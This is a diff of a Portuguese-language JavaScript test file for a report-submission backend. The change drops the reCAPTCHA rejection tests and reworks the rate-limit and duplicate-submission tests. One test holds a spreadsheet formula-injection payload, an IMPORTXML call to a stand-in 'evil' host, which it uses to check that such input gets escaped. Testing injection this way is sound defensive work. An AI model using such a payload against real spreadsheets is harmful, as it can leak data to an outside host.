@@ -116,28 +116,12 @@ test('origem não permitida → 403', () => {
   assert.equal(r._status, 403);
 });
 
-test('reCAPTCHA: sem token, action errada, score baixo e hostname errado → 403', () => {
+test('reCAPTCHA removido: envio sem token ou com score baixo é aceito', () => {
   const env = criarAmbiente();
-  assert.equal(env.post(payloadValido(env, { recaptcha_token: '' }))._status, 403);
-  assert.equal(env.post(payloadValido(env, { recaptcha_token: 'acao_errada' }))._status, 403);
-
-  env.ctx.__fetchMock = () => ({
-    getContentText: () => JSON.stringify({ success: true, score: 0.05, action: 'relatorio_bs', hostname: 'balanco-social-idrparana.github.io' }),
-  });
-  assert.equal(env.post(payloadValido(env))._status, 403);
-
-  env.ctx.__fetchMock = () => ({
-    getContentText: () => JSON.stringify({ success: true, score: 0.9, action: 'relatorio_bs', hostname: 'site-malicioso.com' }),
-  });
-  assert.equal(env.post(payloadValido(env))._status, 403);
-  env.ctx.__fetchMock = null;
-});
-
-test('falha de rede no siteverify vira 403 controlado, não 500', () => {
-  const env = criarAmbiente();
-  env.ctx.__fetchMock = () => { throw new Error('rede fora'); };
-  const r = env.post(payloadValido(env));
-  assert.equal(r._status, 403);
+  assert.equal(env.post(payloadValido(env, { recaptcha_token: '' }))._status, 200);
+  const env2 = criarAmbiente();
+  env2.ctx.__fetchMock = () => { throw new Error('siteverify não deveria ser chamado'); };
+  assert.equal(env2.post(payloadValido(env2))._status, 200);
 });
 
 test('campo acima do teto server-side → 400 apontando o campo', () => {
@@ -191,11 +175,40 @@ test('MIME fora da lista → 400', () => {
 
 // ─── Rate limits ─────────────────────────────────────────────────────────────
 
-test('mesmo e-mail em sequência → 429 (consumo ocorre após o sucesso)', () => {
+test('mesmo e-mail pode enviar relatórios de AÇÕES DIFERENTES em sequência', () => {
   const env = criarAmbiente();
   assert.equal(env.post(payloadValido(env))._status, 200);
   const r = env.post(payloadValido(env, { titulo: 'Outro título' }));
+  assert.equal(r._status, 200, JSON.stringify(r));
+  assert.equal(env.get().total, 2);
+});
+
+test('reenvio acidental (mesmo e-mail + mesmo título) → 409 sem gravar nem revelar protocolo', () => {
+  const env = criarAmbiente();
+  const primeiro = env.post(payloadValido(env, { titulo: 'Tecnologia X' }));
+  assert.equal(primeiro._status, 200);
+  const r = env.post(payloadValido(env, { titulo: '  tecnologia   x ' }));
+  assert.equal(r._status, 409);
+  assert.ok(!JSON.stringify(r).includes(primeiro.protocolo), 'vazou o protocolo');
+  assert.equal(env.aba('relatorios').getLastRow(), 2);
+});
+
+test('reenvio do mesmo título FORA da janela de duplicata é aceito', () => {
+  const env = criarAmbiente();
+  assert.equal(env.post(payloadValido(env))._status, 200);
+  const cols = env.ctx.SCHEMA.relatorios;
+  env.aba('relatorios').linhas[1][cols.indexOf('criado_em')] = new Date(Date.now() - 31 * 60000);
+  assert.equal(env.post(payloadValido(env))._status, 200);
+});
+
+test('cota de relatórios novos por e-mail/hora → 429 (consumida só após sucesso)', () => {
+  const env = criarAmbiente();
+  const limite = env.ctx.LIMITS.RATE_NEW_PER_EMAIL_HOURLY;
+  env.cache.put('rl:novo:' + env.ctx.bucketHora() + ':' + env.ctx.hashIP('servidor@idr.pr.gov.br'), String(limite - 1), 3600);
+  assert.equal(env.post(payloadValido(env, { titulo: 'A' }))._status, 200);
+  const r = env.post(payloadValido(env, { titulo: 'B' }));
   assert.equal(r._status, 429);
+  assert.match(r.erro, /relatórios novos/);
 });
 
 test('validação que falha NÃO consome a cota do e-mail', () => {
@@ -272,8 +285,9 @@ test('texto iniciado por "=" é escapado na planilha e no diagnóstico de duplic
   const linha = env.aba('relatorios').linhas[1];
   assert.equal(linha[cols.indexOf('titulo')], "'=IMPORTXML(\"http://evil\";A1)");
 
-  // duplicata: mesmo e-mail + título, outro protocolo
+  // duplicata: mesmo e-mail + título, outro protocolo (fora da janela de 409)
   env.zerarRateLimits();
+  env.aba('relatorios').linhas[1][cols.indexOf('criado_em')] = new Date(Date.now() - 60 * 60000);
   assert.equal(env.post(payload)._status, 200);
   env.ctx.gravarDiagnosticoDuplicatas();
   const diag = env.aba('_diag_duplicatas');
